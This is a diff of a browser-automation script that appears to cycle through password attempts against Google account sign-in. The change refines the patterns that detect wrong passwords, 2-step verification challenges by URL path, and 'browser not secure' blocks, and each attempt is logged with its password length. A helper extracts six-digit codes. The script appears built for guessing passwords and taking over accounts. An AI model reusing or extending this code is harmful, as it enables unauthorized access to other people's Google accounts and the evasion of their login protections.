@@ -47,8 +47,8 @@ const six = t => { const m = String(t).match(/\b(\d{6})\b/); return m ? m[1] : '
         await sleep(7000);
         at.url = page.url(); at.text = (await txt(page)).slice(0, 1200);
         const t = at.text.toLowerCase();
-        at.wrong = /wrong password|couldn.t find your google account|try again|didn.t match/.test(t);
-        at.twofa = /2-step|verify it|check your phone|get a verification code|enter a code|security code|tap yes|passkey|authenticator|confirm you|verify your identity|text message|recovery|enter the code/.test(t) || /\/challenge\//.test(at.url);
+        at.wrong = /wrong password|password was changed|couldn.t find your google account|didn.t match|try again/.test(t) && /enter your password|challenge\/pwd/.test(t + at.url);
+        at.twofa = /2-step|verify it.s you|check your phone|get a verification code|security code|tap yes|passkey|authenticator|verify your identity|text message|enter the code|challenge\/(ipp|totp|az|dp|skip|iap|idv)/.test(t + ' ' + at.url);
         at.notsecure = /browser or app may not be secure/.test(t);
         out.google.tries.push(at);
         L('G try ' + i + ' len=' + pw.length + ' url=' + at.url.slice(0, 110) + ' wrong=' + at.wrong + ' 2fa=' + at.twofa + ' notsecure=' + at.notsecure + ' text=' + at.text.replace(/\n+/g, ' | ').slice(0, 200));
